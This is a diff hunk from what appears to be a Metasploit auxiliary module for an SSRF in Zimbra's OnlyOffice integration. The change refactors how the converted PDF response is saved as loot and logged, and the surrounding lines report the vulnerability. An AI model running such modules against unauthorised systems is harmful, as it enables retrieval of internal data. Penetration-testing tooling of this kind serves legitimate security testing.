@@ -105,10 +105,10 @@ class MetasploitModule < Msf::Auxiliary
       result = zimbra_onlyoffice_conversion_pdf(context, @conversion_key, timeout: datastore['CONVERSION_TIMEOUT'])
       fail_for_result!(result, 'PDF retrieval')
 
-      saved = zimbra_store_loot('zimbra.onlyoffice.ssrf', 'application/pdf', rhost, result[:data], 'converted-response.pdf', 'OnlyOffice-converted SSRF response', @onlyoffice_service)
-      path = saved.fetch(:path)
+      saved = zimbra_store_loot('zimbra.onlyoffice.ssrf', 'application/pdf', rhost, result[:data], 'converted-response.pdf', 'OnlyOffice-converted SSRF response', @onlyoffice_service) do |path|
+        print_good("Saved #{result[:data].bytesize} converted bytes to #{path}")
+      end
       zimbra_print_loot_warning(saved)
-      print_good("Saved #{result[:data].bytesize} converted bytes to #{path}")
       proof = 'An editor JWT retrieved the converted response to an unsigned operator-selected source URL'
       report_vuln(host: rhost, name: fullname, refs: references, info: proof, service: @onlyoffice_service)
       print_status("Conversion #{@conversion_key} remains until normal OnlyOffice expiry")
